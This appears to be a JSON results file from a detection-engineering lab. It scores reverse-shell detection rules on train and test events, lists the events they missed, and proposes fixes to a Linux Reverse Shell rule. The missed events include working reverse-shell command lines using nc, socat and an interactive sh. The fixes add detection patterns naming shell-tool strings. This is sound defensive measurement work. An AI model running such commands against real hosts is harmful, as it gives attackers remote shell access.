@@ -1,0 +1,168 @@
+{
+  "day": 1,
+  "labs": [
+    {
+      "technique": "T1059.004",
+      "split": "train",
+      "id": 1,
+      "lab": "D1 T1059.004 Unix shell: reverse shell (train)",
+      "day": 1,
+      "techniques": [
+        "T1059.004"
+      ],
+      "malicious": 6,
+      "detected": 3,
+      "detection_pct": 50.0,
+      "benign": 22,
+      "false_positives": 2,
+      "fp_by_rule": {
+        "System Information Discovery": 1,
+        "Curl Usage on Linux": 1
+      },
+      "caught_by": [
+        "Bash Interactive Shell",
+        "Linux Reverse Shell",
+        "Named Pipe Created Via Mkfifo",
+        "Potential Perl Reverse Shell Execution",
+        "Potentially Suspicious Named Pipe Created Via Mkfifo"
+      ],
+      "missed": [
+        {
+          "Computer": "core-mme-02",
+          "User": "root",
+          "Image": "/bin/sh",
+          "CommandLine": "/bin/sh -i",
+          "ParentImage": "/usr/bin/bash"
+        },
+        {
+          "Computer": "core-mme-02",
+          "User": "root",
+          "Image": "/usr/bin/nc",
+          "CommandLine": "nc 10.66.0.66 4444",
+          "ParentImage": "/usr/bin/bash"
+        },
+        {
+          "Computer": "core-mme-02",
+          "User": "root",
+          "Image": "/bin/sh",
+          "CommandLine": "/bin/sh -i",
+          "ParentImage": "/usr/bin/perl"
+        }
+      ],
+      "solved_at": 1796576874.2746112,
+      "first": {
+        "detection_pct": 50.0,
+        "false_positives": 2,
+        "at": 1796576874.2746112
+      }
+    },
+    {
+      "technique": "T1059.004",
+      "split": "test",
+      "id": 2,
+      "lab": "D1 T1059.004 Unix shell: reverse shell (test)",
+      "day": 1,
+      "techniques": [
+        "T1059.004"
+      ],
+      "malicious": 3,
+      "detected": 2,
+      "detection_pct": 66.7,
+      "benign": 22,
+      "false_positives": 2,
+      "fp_by_rule": {
+        "System Information Discovery": 1,
+        "Curl Usage on Linux": 1
+      },
+      "caught_by": [
+        "Linux Reverse Shell",
+        "Python Reverse Shell Execution Via PTY And Socket Modules"
+      ],
+      "missed": [
+        {
+          "Computer": "core-mme-02",
+          "User": "root",
+          "Image": "/usr/bin/socat",
+          "CommandLine": "socat exec:bash -li,pty,stderr,setsid,sigint,sane tcp:10.66.0.66:4444",
+          "ParentImage": "/usr/bin/bash"
+        }
+      ],
+      "solved_at": 1796576874.3073282,
+      "first": {
+        "detection_pct": 66.7,
+        "false_positives": 2,
+        "at": 1796576874.3073282
+      }
+    }
+  ],
+  "alerts": 9,
+  "fixes_proposed": [
+    {
+      "rule": "Inline Python Execution - Spawn Shell Via OS System Library",
+      "proposed": false,
+      "changes": [],
+      "before": 49.0,
+      "after": 49.0
+    },
+    {
+      "rule": "Linux Reverse Shell",
+      "proposed": true,
+      "changes": [
+        "Added '/dev/udp/' to CommandLine|contains in selection 'selection'.",
+        "Added ' -e /bin/' to CommandLine|contains in selection 'selection'.",
+        "Added 'socket.socket' to CommandLine|contains in selection 'selection'.",
+        "Added '/tmp/f' to CommandLine|contains in selection 'selection'.",
+        "Added 'getprotobyname' to CommandLine|contains in selection 'selection'.",
+        "Set status: test.",
+        "Wrote a description.",
+        "Set author.",
+        "Documented falsepositives."
+      ],
+      "before": 63.0,
+      "after": 91.7
+    },
+    {
+      "rule": "Potential Netcat Reverse Shell Execution",
+      "proposed": false,
+      "changes": [],
+      "before": 49.0,
+      "after": 49.0
+    },
+    {
+      "rule": "Suspicious Download and Execute Pattern via Curl/Wget",
+      "proposed": false,
+      "changes": [],
+      "before": 49.0,
+      "after": 49.0
+    }
+  ],
+  "approved": 1,
+  "blind": [],
+  "progress": {
+    "solved": 2,
+    "days": [
+      {
+        "day": 1,
+        "labs": 2,
+        "train_events": 6,
+        "train_first_pct": 50.0,
+        "train_now_pct": 50.0,
+        "test_events": 3,
+        "test_first_pct": 66.7,
+        "test_now_pct": 66.7
+      }
+    ],
+    "overall": {
+      "train": {
+        "events": 6,
+        "detected": 3,
+        "pct": 50.0
+      },
+      "test": {
+        "events": 3,
+        "detected": 2,
+        "pct": 66.7
+      }
+    }
+  }
+}
